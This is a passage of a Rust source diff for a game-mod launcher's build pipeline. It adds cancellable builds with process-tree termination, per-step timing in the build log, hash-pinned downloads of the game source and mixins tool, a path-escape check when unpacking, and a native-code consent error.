+    pub fn shown(&self) -> String {
+        match self {
+            Self::Rust(_) => tr("Downloading the compiler").into(),
+            Self::Tool => tr("Getting the mod tools ready").into(),
+            Self::Source(_) | Self::Crates | Self::Plan(..) => tr("Getting ready to build").into(),
+            Self::Mixins | Self::CachedMixins | Self::PrebuiltMods => {
+                tr("Preparing your mods").into()
+            }
+            Self::Tools { done, total, .. } => trf(
+                "Downloading the mod tools: {done} of {total} MB",
                 &[
-                    ("duration", &duration_label(*secs)),
-                    ("profile", profile.name()),
-                    ("plan", tr(plan.kind())),
+                    ("done", &(done / 1_000_000).to_string()),
+                    ("total", &total.div_ceil(1_000_000).max(1).to_string()),
                 ],
             ),
+            Self::ToolsKept { .. } => tr("Using the mod tools already downloaded").into(),
+            Self::Compile { .. } => tr("Building the game with your mods").into(),
+            Self::Mod { id, done, total } => trf(
+                "Building {mod} ({done} of {total})",
+                &[
+                    ("mod", id),
+                    ("done", &done.to_string()),
+                    ("total", &total.to_string()),
+                ],
+            ),
+            _ => self.label(),
         }
     }
 }
@@ -1373,47 +1322,173 @@ impl Step {
 /// Runs `cmd`, its output appended to the build log; `line` sees each line of its standard error.
 /// An error ends with its first `error` lines and the last lines: a failed build script's output
 /// alone could push the line naming its crate out of the last ones.
-fn run(mut cmd: Command, what: &str, mut line: impl FnMut(&str)) -> Result<(), String> {
+fn run(cmd: Command, what: &str, line: impl FnMut(&str)) -> Result<(), String> {
+    run_checked(cmd, what, line, None).map_err(|e| e.error)
+}
+
+/// A failed command, with diagnostic ownership for build isolation.
+struct Ran {
+    error: String,
+}
+
+fn run_checked(
+    mut cmd: Command,
+    what: &str,
+    mut line: impl FnMut(&str),
+    stdout_file: Option<fs::File>,
+) -> Result<(), Ran> {
+    let ran = |error: String| Ran { error };
     let mut log = fs::OpenOptions::new()
         .create(true)
         .append(true)
         .open(log_path())
-        .map_err(|e| e.to_string())?;
+        .map_err(|e| ran(e.to_string()))?;
+    if CANCEL.load(Ordering::Relaxed) {
+        return Err(ran(CANCELLED.into()));
+    }
     let _ = writeln!(log, "$ {cmd:?}");
-    let stdout = log.try_clone().map_err(|e| e.to_string())?;
+    cmd.stdout(match stdout_file {
+        Some(file) => file,
+        None => log.try_clone().map_err(|e| ran(e.to_string()))?,
+    });
+    #[cfg(unix)]
+    std::os::unix::process::CommandExt::process_group(&mut cmd, 0);
+    let started = std::time::Instant::now();
     let mut child = cmd
-        .stdout(stdout)
         .stderr(Stdio::piped())
         .spawn()
-        .map_err(|e| format!("Could not start {what}: {e}"))?;
-    let mut tail = std::collections::VecDeque::new();
-    let mut errors = Vec::new();
-    for text in BufReader::new(child.stderr.take().expect("piped"))
-        .lines()
-        .map_while(Result::ok)
-    {
-        if let Some(kept) = log_text(&text) {
-            let _ = writeln!(log, "{kept}");
+        .map_err(|e| ran(app_control(format!("Could not start {what}: {e}"))))?;
+    let finished = Arc::new(AtomicBool::new(false));
+    let watcher = {
+        let (pid, finished) = (child.id(), finished.clone());
+        std::thread::spawn(move || {
+            while !finished.load(Ordering::Relaxed) {
+                if CANCEL.load(Ordering::Relaxed) {
+                    kill_tree(pid);
+                    return;
+                }
+                std::thread::sleep(std::time::Duration::from_millis(100));
+            }
+        })
+    };
+    std::thread::scope(|_scope| {
+        let mut tail = std::collections::VecDeque::new();
+        let mut errors = Vec::new();
+        let mut blocked = false;
+        for text in BufReader::new(child.stderr.take().expect("piped"))
+            .lines()
+            .map_while(Result::ok)
+        {
+            if let Some(kept) = log_text(&text) {
+                let _ = writeln!(log, "{kept}");
+            }
+            line(&text);
+            blocked |= rust_toolchain::blocked_by_app_control(&text);
+            if text.starts_with("error") && errors.len() < 4 {
+                errors.push(text.clone());
+            }
+            if tail.len() == 12 {
+                tail.pop_front();
+            }
+            tail.push_back(text);
         }
-        line(&text);
-        if text.starts_with("error") && errors.len() < 4 {
-            errors.push(text.clone());
+        let status = child.wait();
+        // Before the watcher's join, which can wait out its 100 ms poll.
+        let took = started.elapsed();
+        finished.store(true, Ordering::Relaxed);
+        let _ = watcher.join();
+        if CANCEL.load(Ordering::Relaxed) {
+            let _ = writeln!(log, "Build cancelled.");
+            return Err(ran(CANCELLED.into()));
         }
-        if tail.len() == 12 {
-            tail.pop_front();
+        let status = status.map_err(|e| ran(e.to_string()))?;
+        if status.success() {
+            // Every command of a native build says how long it took, so the log accounts for
+            // the whole build and not only the steps that time themselves. The command's stdout
+            // went into this log and may not have ended its last line.
+            let mut last = *b"\n";
+            if let Ok(mut read) = fs::File::open(log_path()) {
+                if read.seek(SeekFrom::End(-1)).is_ok() {
+                    let _ = read.read_exact(&mut last);
+                }
+            }
+            let _ = writeln!(
+                log,
+                "{}{}",
+                if last[0] == b'\n' { "" } else { "\n" },
+                trf(
+                    "{step}: {ms} ms",
+                    &[("step", what), ("ms", &took.as_millis().to_string())],
+                )
+            );
+            return Ok(());
         }
-        tail.push_back(text);
+        let tail: Vec<String> = tail.into();
+        let error =
+            diagnostics::with_internals_hint(failure(what, &status.to_string(), &errors, &tail));
+        Err(Ran {
+            error: match blocked {
+                true => with_app_control(error),
+                false => app_control(error),
+            },
+        })
+    })
+}
+
+/// What a cancelled build fails with: the card shows no error for it.
+pub const CANCELLED: &str = "Build cancelled";
+
+/// Ends the build with [`CANCELLED`] when the player cancelled it: checked between stages and
+/// before anything is installed or selected, so a cancel never ends as a finished build.
+fn check_cancelled() -> Result<(), String> {
+    if CANCEL.load(Ordering::Relaxed) {
+        return Err(CANCELLED.into());
     }
-    let status = child.wait().map_err(|e| e.to_string())?;
-    if status.success() {
-        return Ok(());
+    Ok(())
+}
+
+static CANCEL: AtomicBool = AtomicBool::new(false);
+
+/// Clears an earlier build's Stop. A build's starter calls it before the build's Stop can be
+/// pressed (the window, before it shows the card and spawns the worker), so a Stop pressed
+/// before the worker runs still ends that build; [`build_then`] doesn't clear it.
+pub fn arm_cancel() {
+    CANCEL.store(false, Ordering::Relaxed);
+}
+
+/// Stops the build under way: its command is killed and the build ends with [`CANCELLED`].
+pub fn cancel() {
+    CANCEL.store(true, Ordering::Relaxed);
+}
+
+/// Ends `pid` and everything it started (cargo's rustc and build scripts).
+fn kill_tree(pid: u32) {
+    #[cfg(unix)]
+    // SAFETY: a negative pid signals the process group `run` made for this command.
+    unsafe {
+        libc::kill(-(pid as i32), libc::SIGTERM);
     }
-    let tail: Vec<String> = tail.into();
-    Err(failure(what, &status.to_string(), &errors, &tail))
+    #[cfg(windows)]
+    let _ = Command::new("taskkill")
+        .args(["/T", "/F", "/PID", &pid.to_string()])
+        .status();
+}
+
+/// `error` led by what to do when Windows' Smart App Control refused one of the build's
+/// programs (#5911): cargo's own lines only say a build script was "never executed".
+fn app_control(error: String) -> String {
+    match rust_toolchain::blocked_by_app_control(&error) {
+        true => with_app_control(error),
+        false => error,
+    }
+}
+
+fn with_app_control(error: String) -> String {
+    format!("{}\n\n{error}", rust_toolchain::smart_app_control())
 }
 
 /// [`run`]'s error: the `errors` lines not already among the last ones (`tail`), then those.
-fn failure(what: &str, status: &str, errors: &[String], tail: &[String]) -> String {
+pub fn failure(what: &str, status: &str, errors: &[String], tail: &[String]) -> String {
     let end = diagnostic(&tail.join("\n")).unwrap_or_else(|| tail.join("\n"));
     let first: Vec<&str> = errors
         .iter()
@@ -1434,12 +1509,61 @@ fn failure(what: &str, status: &str, errors: &[String], tail: &[String]) -> Stri
     )
 }
 
-/// A horizon-mixins diagnostic (`{"code", "message", "file"}`) in one line.
+/// The mod among `ids` whose own compile `error` reports ([`failure`] led by `prebuilt::compiling`).
+pub fn compile_failed_mod<'a>(error: &str, ids: &'a [String]) -> Option<&'a String> {
+    ids.iter()
+        .find(|id| error.contains(&format!("{} failed (", compiling_mod(id))))
+}
+
+/// The mod among `ids` whose build script or features stopped the build `error` describes, and
+/// why: `error` holds that refusal word for word (the build log keeps it).
+pub fn refused_mod<'a>(error: &str, ids: &'a [String]) -> Option<(&'a String, Refusal)> {
+    ids.iter().find_map(|id| {
+        [
+            Refusal::BuildScript { mod_id: id.clone() },
+            Refusal::Features { mod_id: id.clone() },
+        ]
+        .into_iter()
+        .find(|refusal| error.contains(&refusal.to_string()))
+        .map(|refusal| (id, refusal))
+    })
+}
+
+/// Extracts the mod id from a mixin manifest or mod file path (e.g. `.../mixins.incoming/<mod_id>/...`
+/// or `.../mods.incoming/<mod_id>/...`).
+fn mod_id_from_file(file: &str) -> Option<&str> {
+    for prefix in ["mixins.incoming", "mods.incoming"] {
+        if let Some(pos) = file.find(prefix) {
+            let rest = &file[pos + prefix.len()..];
+            let sub = rest.trim_start_matches(['/', '\\']);
+            if let Some(end) = sub.find(['/', '\\']) {
+                let id = &sub[..end];
+                if !id.is_empty() {
+                    return Some(id);
+                }
+            }
+        }
+    }
+    None
+}
+
+/// A horizon-mixins diagnostic (`{"code", "message", "file"}`) in one line, led by the mod it
+/// names (`mod_id`, its `injection_id`, or extracted from its `file` path for `E_MODULE_CONFLICT`),
+/// so a player with several mods sees which one doesn't apply to the build's Horizon: their files'
+/// paths are deep in the launcher's folder.
 fn diagnostic(text: &str) -> Option<String> {
     let start = text.find('{')?;
     let value: serde_json::Value = serde_json::from_str(&text[start..]).ok()?;
+    let mod_id = value["mod_id"]
+        .as_str()
+        .or_else(|| value["file"].as_str().and_then(mod_id_from_file));
+    let culprit = match (mod_id, value["injection_id"].as_str()) {
+        (Some(m), Some(i)) => format!("{m} ({i}): "),
+        (Some(m), None) => format!("{m}: "),
+        _ => String::new(),
+    };
     let mut line = format!(
-        "{}: {}",
+        "{culprit}{}: {}",
         value["code"].as_str()?,
         value["message"].as_str()?
     );
@@ -1449,25 +1573,73 @@ fn diagnostic(text: &str) -> Option<String> {
     Some(line)
 }
 
-/// horizon-mixins at commit `rev`, built once with the launcher's cargo (`cargo install --locked`);
-/// `progress` hears [`Step::Tool`] only when it is built.
+/// horizon-mixins at commit `rev`, built once with the launcher's cargo (`cargo install --locked`)
+/// from the source the releases list pins; `progress` hears [`Step::Tool`] only when it is built.
 fn tool(rust: &Toolchain, rev: &str, progress: &impl Fn(Step)) -> Result<PathBuf, String> {
     let dir = root().join("tools").join(&rev[..12]);
     let bin = dir
         .join("bin")
         .join(format!("horizon-mixins{}", std::env::consts::EXE_SUFFIX));
-    if !bin.is_file() {
+    let key = format!("horizon-mixins@{rev}");
+    let pin = listed(|snapshot| Ok(pinned_object(snapshot, &key)?.sha256.clone()))?;
+    if !bin.is_file() || !made_under(&dir, &pin) {
         progress(Step::Tool);
+        let _ = fs::remove_file(dir.join(PIN));
+        let partial = dir.join(".source");
+        let top = unpack_object_until(
+            &format!("horizon-mixins@{rev}"),
+            &partial,
+            256 << 20,
+            &|| Ok(()),
+        )?;
         let mut cmd = rust.command(&rust.cargo());
         rust_toolchain::low_priority(&mut cmd);
-        cmd.args([
-            "install", "--locked", "--git", MIXINS_GIT, "--rev", rev, "--root",
-        ])
-        .arg(&dir)
-        .arg("horizon-mixins-cli");
-        run(cmd, "Building horizon-mixins", |_| {})?;
+        rust.configure_cargo(&mut cmd);
+        cmd.args(["install", "--locked", "--path"])
+            .arg(top.join("crates/horizon-mixins-cli"))
+            .arg("--root")
+            .arg(&dir);
+        let built = run(cmd, "Building horizon-mixins", |_| {});
+        let _ = fs::remove_dir_all(&partial);
+        built?;
+        fs::write(dir.join(PIN), &pin).map_err(|e| e.to_string())?;
     }
+    crate::storage::mark_used(&dir).map_err(cache_error)?;
     Ok(bin)
+}
+
+/// The current list's digest of the Horizon source at `revision`.
+fn source_pin(revision: &str) -> Result<String, String> {
+    listed(|snapshot| {
+        Ok(pinned_object(snapshot, &format!("horizon@{revision}"))?
+            .sha256
+            .clone())
+    })
+}
+
+/// The file in a cache folder naming the list's digest of what the folder was made from.
+const PIN: &str = ".pin";
+
+/// Whether the cache folder `dir` was made from what the current list pins at `pin`: one made
+/// before the lists, or under another pin, is made again, never reused.
+fn made_under(dir: &Path, pin: &str) -> bool {
+    fs::read_to_string(dir.join(PIN)).is_ok_and(|made| made == pin)
+}
+
+/// External mixins traverse ordinary module declarations, not generated OUT_DIR includes.
+/// Prepare their input separately so neither the downloaded source nor a cached snapshot changes.
+fn prepare_mixins_source(source: &Path, prepared: &Path) -> Result<(), String> {
+    // sync removes old files, not their directories. A leftover area directory without its
+    // marker would make module discovery refuse the next revision after an interrupted build.
+    if prepared.exists() {
+        fs::remove_dir_all(prepared).map_err(|e| format!("{}: {e}", prepared.display()))?;
+    }
+    let result = sync(source, prepared)
+        .and_then(|()| horizon_platform::mod_build::api_gen::materialize_game_modules(prepared));
+    if result.is_err() {
+        let _ = fs::remove_dir_all(prepared);
+    }
+    result
 }
 
 /// `horizon-mixins apply`: the mods in `mods` applied to `source`, into `out`. It runs
@@ -1480,45 +1652,12 @@ fn apply(rust: &Toolchain, tool: &Path, source: &Path, mods: &Path, out: &Path) 
     cmd
 }
 
-/// The build of the game in `stage` with `profile` (game-build.yml's, for `Release`) and
-/// `target`'s features, into `target`. It starts outside any Cargo configuration of the
-/// player's ([`rust_toolchain::outside_configs`]), so only the workspace's own
-/// (`stage/.cargo/config.toml`, when it has one) applies. A server build compiles headless:
-/// `--no-default-features` (the server build, docs/server.md), keeping the `mods` feature when
-/// the source has one.
-fn compile(
-    rust: &Toolchain,
-    stage: &Path,
-    target: Target,
-    target_dir: &Path,
-    profile: Profile,
-    package: &str,
-) -> Command {
-    let mut cmd = cargo(rust, stage, "build");
-    // Cargo's progress bar (units done of the total) is read from its output. Incremental
-    // compilation, the `fast` profile's, is not turned off by the player's environment: the
-    // toolchain's command drops `CARGO_INCREMENTAL` and `CARGO_BUILD_*`.
-    cmd.env("CARGO_TARGET_DIR", target_dir)
-        .env("CARGO_TERM_PROGRESS_WHEN", "always")
-        .env("CARGO_TERM_PROGRESS_WIDTH", "100");
-    let (cargo_profile, configs) = profile.cargo();
-    cmd.args(["--locked", "--profile", cargo_profile]);
-    cmd.args(configs.iter().flat_map(|config| ["--config", config]));
-    if target == Target::Server {
-        cmd.arg("--no-default-features");
-    }
-    if has_mods_feature(stage) {
-        cmd.args(["--features", FEATURES]);
-    }
-    cmd.args(["-p", package, "--bin", "horizon-client"]);
-    cmd
-}
-
 /// The launcher's cargo running `subcommand` on the workspace `dir`, at low priority, with only
 /// the workspace's own Cargo configuration ([`compile`]).
 fn cargo(rust: &Toolchain, dir: &Path, subcommand: &str) -> Command {
     let mut cmd = rust.command(&rust.cargo());
     rust_toolchain::low_priority(&mut cmd);
+    rust.configure_cargo(&mut cmd);
     cmd.arg(subcommand);
     let config = dir.join(".cargo").join("config.toml");
     if config.is_file() {
@@ -1528,130 +1667,137 @@ fn cargo(rust: &Toolchain, dir: &Path, subcommand: &str) -> Command {
     cmd
 }
 
-/// Checks the mods' crates (`native-crates/`) against `source`'s `Cargo.lock`, Horizon's own.
-/// horizon-mixins already wrote them into `stage`'s lock (and refused a crate the lock lacks,
-/// `E_CRATE_DEPENDENCY`), leaving every other package as it was: this checks that again, a crate
-/// they name must be in Horizon's lock and every package downloaded exactly as there. Then the
-/// crates are fetched, so a feature turning on a dependency the lock lacks fails here, readably.
-fn lock_crates(
-    rust: &Toolchain,
-    source: &Path,
-    stage: &Path,
-    mods: &[Bundle],
-) -> Result<(), String> {
-    let read = |dir: &Path| {
-        let path = dir.join("Cargo.lock");
-        fs::read_to_string(&path).map_err(|e| format!("{}: {e}", path.display()))
-    };
-    let horizon = crates::downloaded(&read(source)?)?;
-    let staged = crates::downloaded(&read(stage)?)?;
-    // `wanted` reads native-crates, which API-only stages do not have.
-    let wanted = if crates::any(stage) {
-        crates::wanted(stage)?
-    } else {
-        Vec::new()
-    };
-    let api_ids: Vec<&str> = mods
-        .iter()
-        .filter(|m| m.api.is_some())
-        .map(|m| m.id.as_str())
-        .collect();
-    if let Some(why) = crates::refused(&horizon, Some(&staged), &wanted, &api_ids) {
-        return Err(why);
-    }
-    // Only this computer's crates: the build needs no others.
-    let mut fetch = cargo(rust, stage, "fetch");
-    fetch.arg("--locked");
-    if let Some(host) = rust_toolchain::host() {
-        fetch.args(["--target", host.target]);
-    }
-    run(fetch, "Downloading the crates", |_| {}).map_err(crates::locked)
+fn read_lock(dir: &Path) -> Result<String, String> {
+    let path = dir.join("Cargo.lock");
+    fs::read_to_string(&path).map_err(|e| format!("{}: {e}", path.display()))
 }
 
-/// Builds the mods' post-build programs with the game's profile in `target`; each step and its
-/// program, in mod order. A bin's file name doesn't include its package, so two mods' bins of the
-/// same name (or one named like the game) are the same file in `target`: each program is copied
-/// to `programs/<step>/` as soon as it is built. horizon-mixins refuses such names too
-/// (`E_POST_BUILD`, horizon-mixins#8); this keeps a bundle built by an older one safe.
-fn post_build_programs(
-    rust: &Toolchain,
-    stage: &Path,
-    target: &Path,
-    programs: &Path,
-    profile: Profile,
-    progress: &impl Fn(Step),
-) -> Result<Vec<(crates::PostBuild, PathBuf)>, String> {
-    let steps = crates::post_builds(stage)?;
-    // The game's settings, so the crates it built are reused.
-    let (profile, configs) = profile.cargo();
-    let _ = fs::remove_dir_all(programs);
-    let mut out = Vec::new();
-    for (i, step) in steps.into_iter().enumerate() {
-        progress(Step::PostBuildCompile(step.mod_id.clone()));
-        let mut cmd = cargo(rust, stage, "build");
-        cmd.env("CARGO_TARGET_DIR", target);
-        cmd.args([
-            "--locked",
-            "--profile",
-            profile,
-            "-p",
-            &step.package,
-            "--bin",
-            &step.bin,
-        ]);
-        cmd.args(configs.iter().flat_map(|config| ["--config", config]));
-        run(
-            cmd,
-            &format!("Building {}'s post-build step", step.mod_id),
-            |_| {},
-        )?;
-        let file = format!("{}{}", step.bin, std::env::consts::EXE_SUFFIX);
-        let program = programs.join(i.to_string()).join(&file);
-        copy_out(&target.join(profile).join(&file), &program)?;
-        out.push((step, program));
-    }
-    Ok(out)
-}
-
-/// Horizon's source at commit `revision`: GitHub's archive of it, unpacked once, with the commit in
-/// `.horizon-revision` (bundles pin it). A Nightly's commit stays downloadable after the Nightly
-/// is gone: its `nightly-source/…` tag keeps it (docs/release-flow.md). Links are left out:
-/// horizon-mixins refuses them, and none is needed to build.
 fn source(revision: &str) -> Result<PathBuf, String> {
+    source_until(revision, &|| Ok(()))
+}
+
+/// [`source`] that asks `stop` before the download and for each file unpacked (a build passes
+/// [`check_cancelled`]; internals sync, outside a build, never stops).
+fn source_until(revision: &str, stop: &dyn Fn() -> Result<(), String>) -> Result<PathBuf, String> {
     let dir = root().join("source").join(revision);
-    if dir.join(".horizon-revision").is_file() {
+    let key = format!("horizon@{revision}");
+    let pin = source_pin(revision)?;
+    if made_under(&dir, &pin) {
+        crate::storage::mark_used(&dir).map_err(cache_error)?;
         return Ok(dir);
     }
-    let archive = format!(
-        "https://codeload.github.com/{}/tar.gz/{revision}",
-        backend::REPO
-    );
     let partial = root().join("source").join(format!(".{revision}.partial"));
-    let top = unpack_archive(&archive, &partial, u64::MAX)?;
-    fs::write(top.join(".horizon-revision"), revision).map_err(|e| e.to_string())?;
+    let top = unpack_object_until(&key, &partial, u64::MAX, stop)?;
+    fs::write(top.join(PIN), &pin).map_err(|e| e.to_string())?;
     let _ = fs::remove_dir_all(&dir);
     fs::rename(&top, &dir).map_err(|e| e.to_string())?;
     let _ = fs::remove_dir_all(&partial);
+    crate::storage::mark_used(&dir).map_err(cache_error)?;
     Ok(dir)
 }
 
 /// GitHub's archive (`.tar.gz`) at `url`, unpacked into the fresh folder `partial`: the archive's
 /// one top folder, which is returned. Links are left out; at most `limit` bytes are unpacked.
-pub(crate) fn unpack_archive(url: &str, partial: &Path, limit: u64) -> Result<PathBuf, String> {
-    use std::io::Read;
-    let _ = fs::remove_dir_all(partial);
-    fs::create_dir_all(partial).map_err(|e| e.to_string())?;
-    let reader = flate2::read::GzDecoder::new(backend::get(url)?.into_reader()).take(limit);
-    let mut tar = tar::Archive::new(reader);
-    for entry in tar.entries().map_err(|e| e.to_string())? {
-        let mut entry = entry.map_err(|e| format!("Download interrupted: {e}"))?;
+/// Unpacks the tar `reader` into `partial`, asking `stop` before each entry: its error ends the
+/// unpack word for word.
+fn unpack_source(
+    reader: impl std::io::Read,
+    partial: &Path,
+    stop: &dyn Fn() -> Result<(), String>,
+) -> Result<(), String> {
+    let mut archive = tar::Archive::new(reader);
+    for entry in archive.entries().map_err(|e| e.to_string())? {
+        stop()?;
+        let mut entry =
+            entry.map_err(|e| trf("Source interrupted: {error}", &[("error", &e.to_string())]))?;
         let kind = entry.header().entry_type();
+        // Match downloaded sources: horizon-mixins refuses links, which the build does not need.
         if !(kind.is_file() || kind.is_dir()) {
             continue;
         }
-        entry
-            .unpack_in(partial)
-            .map_err(|e| format!("Could not unpack the source: {e}"))?;
+        if !entry.unpack_in(partial).map_err(|e| {
+            trf(
+                "Could not unpack the source: {error}",
+                &[("error", &e.to_string())],
+            )
+        })? {
+            return Err(tr("The source archive contains a path outside its folder.").into());
+        }
+    }
+    Ok(())
+}
+
+pub(crate) fn unpack_archive(url: &str, partial: &Path, limit: u64) -> Result<PathBuf, String> {
+    unpack_archive_until(url, partial, limit, &|| Ok(()))
+}
+
+/// [`unpack_archive`] that asks `stop` before the download and for each file unpacked: its
+/// error ends it word for word, and `partial` is removed with what was unpacked so far.
+pub(super) fn unpack_archive_until(
+    url: &str,
+    partial: &Path,
+    limit: u64,
+    stop: &dyn Fn() -> Result<(), String>,
+) -> Result<PathBuf, String> {
+    use std::io::Read;
+    stop()?;
+    let _ = fs::remove_dir_all(partial);
+    fs::create_dir_all(partial).map_err(|e| e.to_string())?;
+    let unpacked = backend::get(url).and_then(|response| {
+        let reader = flate2::read::GzDecoder::new(response.into_reader()).take(limit);
+        unpack_source(reader, partial, stop)
+    });
+    if let Err(error) = unpacked {
+        let _ = fs::remove_dir_all(partial);
+        // A request that failed while Stop was pending ends as the stop, not as its error.
+        stop()?;
+        return Err(error);
+    }
+    // The archive's one top folder (<repo>-<commit>/) is the source's root.
+    fs::read_dir(partial)
+        .map_err(|e| e.to_string())?
+        .flatten()
+        .map(|e| e.path())
+        .find(|p| p.is_dir())
+        .ok_or_else(|| "The source archive is empty.".into())
+}
+
+/// The source `key` the releases list pins, downloaded whole from its bases and checked, then
+/// unpacked as [`unpack_archive_until`] does.
+pub(super) fn unpack_object_until(
+    key: &str,
+    partial: &Path,
+    limit: u64,
+    stop: &dyn Fn() -> Result<(), String>,
+) -> Result<PathBuf, String> {
+    use std::io::Read;
+    stop()?;
+    let lists = lists();
+    let snapshot = lists.as_ref().as_ref().map_err(String::clone)?;
+    let object = pinned_object(snapshot, key)?;
+    let _ = fs::remove_dir_all(partial);
+    fs::create_dir_all(partial).map_err(|e| e.to_string())?;
+    // Downloaded whole and checked before anything is unpacked.
+    let archive = partial.with_extension("tar.gz");
+    let unpacked = crate::dist::download(
+        &snapshot.releases()?.bases,
+        "objects",
+        (&object.sha256, &object.sha256, Some(object.size)),
+        &archive,
+        &|_| {},
+        stop,
+    )
+    .and_then(|()| fs::File::open(&archive).map_err(|e| e.to_string()))
+    .and_then(|file| {
+        let reader = flate2::read::GzDecoder::new(file).take(limit);
+        unpack_source(reader, partial, stop)
+    });
+    let _ = fs::remove_file(&archive);
+    if let Err(error) = unpacked {
+        let _ = fs::remove_dir_all(partial);
+        // A request that failed while Stop was pending ends as the stop, not as its error.
+        stop()?;
+        return Err(error);
     }
     // The archive's one top folder (<repo>-<commit>/) is the source's root.
     fs::read_dir(partial)
@@ -1663,7 +1809,10 @@ pub(crate) fn unpack_archive(url: &str, partial: &Path, limit: u64) -> Result<Pa
 }
 
 /// Makes `to` hold `from`'s files, writing only those that changed, so Cargo, which goes by file
-/// times, recompiles only what the mods changed.
+/// times, recompiles only what the mods changed. A file written gets the current time, not
+/// `from`'s: a copy keeps the original's time on Windows and macOS, and an unpacked source has
+/// its commit's, which can be older than the last build. Cargo would take that file for one it
+/// already compiled and link the older crate (#10421).
 fn sync(from: &Path, to: &Path) -> Result<(), String> {
     let new = files(from)?;
     let old = if to.is_dir() { files(to)? } else { Vec::new() };
@@ -1671,7 +1820,10 @@ fn sync(from: &Path, to: &Path) -> Result<(), String> {
         let target = to.join(name);
         if fs::read(&target).ok() != fs::read(path).ok() {
             fs::create_dir_all(target.parent().unwrap_or(to)).map_err(|e| e.to_string())?;
-            fs::copy(path, &target).map_err(|e| format!("{}: {e}", target.display()))?;
+            fs::copy(path, &target)
+                .and_then(|_| fs::File::options().write(true).open(&target))
+                .and_then(|file| file.set_modified(std::time::SystemTime::now()))
+                .map_err(|e| format!("{}: {e}", target.display()))?;
         }
     }
     for (name, path) in old {
@@ -1684,34 +1836,27 @@ fn sync(from: &Path, to: &Path) -> Result<(), String> {
 
 /// Copy a bundle without its API package's Cargo build output.
 fn copy_bundle(bundle: &Bundle, to: &Path) -> Result<(), String> {
-    let root = bundle.dir.canonicalize().map_err(|e| e.to_string())?;
-    let skip = api_target(&root, bundle.api.as_deref())?;
-    backend::copy_dir_except(&root, to, skip.as_deref()).map_err(|e| e.to_string())
+    package::copy(bundle, to)
 }
 
-/// Stage only manifests horizon-mixins can apply, after trait injections are prepared.
-fn stage_mixins(mods: &[Bundle], to: &Path) -> Result<(), String> {
+/// Stage supporting modules for horizon-mixins, before applying mixins.
+fn stage_mixins(mods: &[Bundle], to: &Path) -> Result<Vec<Bundle>, String> {
     if to.exists() {
         fs::remove_dir_all(to).map_err(|e| e.to_string())?;
     }
     fs::create_dir_all(to).map_err(|e| e.to_string())?;
-    for bundle in mods.iter().filter(|b| b.mixins_content) {
-        copy_bundle(bundle, &to.join(&bundle.id))?;
+    let mut staged = Vec::new();
+    for bundle in mods.iter().filter(|bundle| bundle.needs_mixins()) {
+        let dir = to.join(&bundle.manifest.id);
+        package::copy_tool_input(bundle, &dir)?;
+        let copied = Bundle {
+            dir,
+            ..bundle.clone()
+        };
+        package::tool_manifest(&copied)?;
+        staged.push(copied);
     }
-    Ok(())
-}
-
-/// The `data/` of the bundles horizon-mixins doesn't apply, staged in `stage` where it stages the
-/// others' (`native-data/<mod id>/`), for `native_data!` and the mods' build steps.
-fn stage_trait_data(mods: &[Bundle], stage: &Path) -> Result<(), String> {
-    for bundle in mods.iter().filter(|b| !b.mixins_content) {
-        let data = bundle.dir.join("data");
-        if data.is_dir() {
-            let to = stage.join("native-data").join(&bundle.id);
-            backend::copy_dir(&data, &to).map_err(|e| format!("{}: {e}", to.display()))?;
-        }
-    }
-    Ok(())
+    Ok(staged)
 }
 
 /// What a build of `folder`'s mods came out as: the version it installed and what it did.
@@ -1720,10 +1865,264 @@ struct Built {
     version: String,
     /// Which case the build was, said before anything ran.
     plan: Plan,
-    /// The profile it compiled with: the chosen one, unless the source has no `[profile.fast]`.
+    /// The profile it compiled with.
     profile: Profile,
     /// How long the whole build took.
     secs: u64,
+    /// The mods turned on that it was built without.
+    left_out: Vec<LeftOut>,
+}
+
+/// Why a native build or internals check stopped.
+#[derive(Debug)]
+pub enum Failed {
+    /// No native-code permission has been recorded for this install.
+    NoConsent,
+    /// These mods stopped it (`error` says how), while `compiling` or before: it can run again
+    /// without them.
+    Mods {
+        left: Vec<LeftOut>,
+        error: String,
+        compiling: bool,
+    },
+    /// Every mod was left out.
+    Nothing,
+    /// Mods this build can't use were saved into worlds: the player chooses (stay, or back the
+    /// worlds up and build without them).
+    Worlds(Box<AtStake>),
+    /// The base version (named) is installed but not prepared. The command line says how to
+    /// prepare it; the window prepares it (`prepare_first`).
+    NotPrepared(String),
+    Other(String),
+}
+
+impl From<String> for Failed {
+    fn from(error: String) -> Self {
+        Self::Other(error)
+    }
+}
+
+impl std::fmt::Display for Failed {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        match self {
+            Self::Mods { error, .. } | Self::Other(error) => f.write_str(error),
+            Self::Worlds(stake) => f.write_str(&stake.text),
+            Self::NotPrepared(tag) => f.write_str(&backend::prepare_hint(tag)),
+            Self::Nothing => f.write_str(tr("There are no mods to build: the folder has none, or every mod was left out.")),
+            Self::NoConsent => f.write_str(tr("Native mods run inside your game with your rights; mixins compile code into the game. Allow native mods in Settings, Storage, or pass --trust-native-code.")),
+        }
+    }
+}
+impl std::error::Error for Failed {}
+
+/// Who started a build: what its failures say, in its log and to its caller.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum Caller {
+    Window,
+    CommandLine,
+}
+
+/// What the player asked of a [`build`]: who asked, and whether the worlds saved with mods it
+/// switches off are backed up first.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub struct Asked {
+    pub caller: Caller,
+    pub back_up: bool,
+}
+
+impl Failed {
+    /// What this failure says to `caller`: the window prepares an unprepared base itself, so
+    /// it never shows the command line's hint (#18659).
+    pub fn said(&self, caller: Caller) -> String {
+        match (self, caller) {
+            (Self::NotPrepared(tag), Caller::Window) => trf(
+                "{version} is not prepared yet. Build again to prepare it first.",
+                &[("version", tag)],
+            ),
+            _ => self.to_string(),
+        }
+    }
+}
+impl From<Failed> for String {
+    fn from(failed: Failed) -> Self {
+        failed.to_string()
+    }
+}
+
+/// Refuse before staging, fetching a prebuilt game or downloading a compiler.
+pub fn require_consent() -> Result<(), Failed> {
+    if backend::Settings::load().native_mods_allowed_at.is_some() {
+        Ok(())
+    } else {
+        Err(Failed::NoConsent)
+    }
+}
+
+/// Isolation and jar-download choices for an explicit build.
+#[derive(Default)]
+struct BuildOptions<'a> {
+    allow_jar_downloads: bool,
+    skip: &'a [LeftOut],
+    registry_consent: Option<&'a dyn Fn(&RegistryInventory) -> bool>,
+    /// The game folder whose worlds a mod switched off for this build must not be lost from:
+    /// the instance's ([`guard_worlds`]).
+    worlds: Option<&'a Path>,
+    /// The player chose to back up the worlds saved with mods this build switches off, then
+    /// build without them.
